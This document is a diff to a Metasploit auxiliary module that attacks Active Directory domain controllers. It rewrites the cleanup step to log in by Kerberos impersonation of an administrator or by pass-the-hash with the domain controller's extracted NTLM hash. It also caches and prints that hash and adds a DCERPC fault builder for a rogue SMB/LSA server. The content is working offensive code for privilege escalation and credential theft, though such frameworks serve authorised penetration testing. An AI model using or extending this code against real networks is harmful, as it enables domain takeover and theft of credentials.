@@ -187,27 +187,58 @@ class MetasploitModule < Msf::Auxiliary
     if @computer_created
       print_status("Deleting the computer account #{computer_info&.name}")
       disconnect_smb(opts.delete(:tree)) if opts[:tree]
-      if @privesc_success
-        # If the privilege escalation succeeded, use the cached TGS
-        # impersonating the admin to delete the computer account
+      tree = cleanup_connect(computer_info&.name)
+      if tree
+        begin
+          delete_account(tree: tree, account_name: computer_info&.name)
+        rescue MsSamrUnknownError => e
+          print_warning("Unable to delete the computer account, this will have to be done manually with an Administrator account (#{e.message})")
+        end
+        begin
+          disconnect_smb(tree)
+        rescue StandardError
+          nil
+        end
+      end
+    end
+  end
+
+  def cleanup_connect(account_name)
+    dc_fqdn = "#{datastore['DC_NAME'].delete_suffix('$')}.#{datastore['DOMAIN']}"
+
+    if @privesc_success
+      begin
         datastore['SMB::Auth'] = Msf::Exploit::Remote::AuthOption::KERBEROS
-        datastore['Smb::Rhostname'] = "#{datastore['DC_NAME']}.#{datastore['DOMAIN']}"
+        datastore['Smb::Rhostname'] = dc_fqdn
         datastore['SMBDomain'] = datastore['DOMAIN']
         datastore['DomainControllerRhost'] = rhost
-        tree = connect_smb(username: datastore['IMPERSONATE'])
-      else
-        tree = connect_smb
+        return connect_smb(username: datastore['IMPERSONATE'])
+      rescue StandardError => e
+        vprint_warning("Kerberos cleanup login failed: #{e.message}")
       end
-      opts = {
-        tree: tree,
-        account_name: computer_info&.name
-      }
+    end
+
+    if @dc_ntlm_hash.present?
       begin
-        delete_account(opts) if opts[:tree] && opts[:account_name]
-      rescue MsSamrUnknownError => e
-        print_warning("Unable to delete the computer account, this will have to be done manually with an Administrator account (#{e.message})")
+        vprint_status('Falling back to pass-the-hash with the DC machine account')
+        dc_name = datastore['DC_NAME'].dup.downcase
+        dc_name += '$' unless dc_name.end_with?('$')
+        datastore['SMB::Auth'] = Msf::Exploit::Remote::AuthOption::NTLM
+        datastore['SMBUser'] = dc_name
+        datastore['SMBPass'] = @dc_ntlm_hash
+        datastore['SMBDomain'] = datastore['DOMAIN']
+        return connect_smb
+      rescue StandardError => e
+        vprint_warning("Pass-the-hash cleanup login failed: #{e.message}")
       end
-      disconnect_smb(opts.delete(:tree)) if opts[:tree]
+    end
+
+    begin
+      datastore['SMB::Auth'] = Msf::Exploit::Remote::AuthOption::NTLM
+      return connect_smb
+    rescue StandardError => e
+      print_warning("Cleanup login failed; delete #{account_name} manually (#{e.message})")
+      nil
     end
   end
 
@@ -475,6 +506,7 @@ class MetasploitModule < Msf::Auxiliary
 
     serialized_pac_credential_data = pac_info_buffer.buffer.pac_element.decrypt_serialized_data(key)
     ntlm_hash = serialized_pac_credential_data.data.extract_ntlm_hash
+    @dc_ntlm_hash = ntlm_hash
     print_good("Found NTLM hash for #{dc_name}: #{ntlm_hash}")
     report_ntlm(realm, dc_name, ntlm_hash)
   end
@@ -2356,19 +2388,31 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def build_lsa_response(opnum, call_id, cont_id, _stub)
-    stub = case opnum
-           when 6, 44  # LsarOpenPolicy / LsarOpenPolicy2
-             build_lsa_open_policy_stub
-           when 7, 46  # LsarQueryInformationPolicy / ...Policy2
-             build_lsa_query_policy_stub
-           when 0      # LsarClose
-             ("\x00".b * 20) + [0].pack('V')
-           else
-             vprint_warning("Rogue SMB: unhandled LSA opnum #{opnum}")
-             [0xC00000BB].pack('V')
-           end
+    case opnum
+    when 6, 44  # LsarOpenPolicy / LsarOpenPolicy2
+      build_dcerpc_response(call_id, build_lsa_open_policy_stub, cont_id)
+    when 7, 46  # LsarQueryInformationPolicy / ...Policy2
+      build_dcerpc_response(call_id, build_lsa_query_policy_stub, cont_id)
+    when 0      # LsarClose
+      build_dcerpc_response(call_id, ("\x00".b * 20) + [0].pack('V'), cont_id)
+    else
+      build_dcerpc_fault(call_id, 0x1C010002)
+    end
+  end
 
-    build_dcerpc_response(call_id, stub, cont_id)
+  def build_dcerpc_fault(call_id, status)
+    body = ''.b
+    body << [0].pack('V')
+    body << [0].pack('V')
+    body << [status].pack('V')
+    body << [0].pack('V')
+
+    hdr = ''.b
+    hdr << [5, 0, 3, 0x03].pack('CCCC')
+    hdr << [0x10, 0, 0, 0].pack('CCCC')
+    hdr << [16 + body.bytesize, 0].pack('vv')
+    hdr << [call_id].pack('V')
+    hdr + body
   end
 
   def build_lsa_open_policy_stub
